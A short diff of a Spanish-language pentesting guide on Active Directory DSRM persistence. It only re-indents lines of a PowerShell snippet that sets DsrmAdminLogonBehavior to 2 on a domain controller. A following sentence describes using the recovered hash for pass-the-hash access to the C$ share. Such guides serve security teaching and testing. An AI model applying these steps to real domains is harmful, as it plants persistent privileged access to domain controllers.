@@ -16,9 +16,9 @@ $lsaPath = 'HKLM:\SYSTEM\CurrentControlSet\Control\Lsa'
 $current = Get-ItemProperty -Path $lsaPath -Name DsrmAdminLogonBehavior -ErrorAction SilentlyContinue
 
 if ($null -eq $current) {
-New-ItemProperty -Path $lsaPath -Name DsrmAdminLogonBehavior -Value 2 -PropertyType DWORD
+    New-ItemProperty -Path $lsaPath -Name DsrmAdminLogonBehavior -Value 2 -PropertyType DWORD
 } else {
-Set-ItemProperty -Path $lsaPath -Name DsrmAdminLogonBehavior -Value 2
+    Set-ItemProperty -Path $lsaPath -Name DsrmAdminLogonBehavior -Value 2
 }
 ```
 El hash recuperado puede utilizarse después en una sesión de pass-the-hash para acceder a recursos como el recurso compartido administrativo `C$`. Para esta cuenta local, utiliza el nombre del equipo del controlador de dominio como valor de `/domain`:<sup>[[3]](#references)</sup>
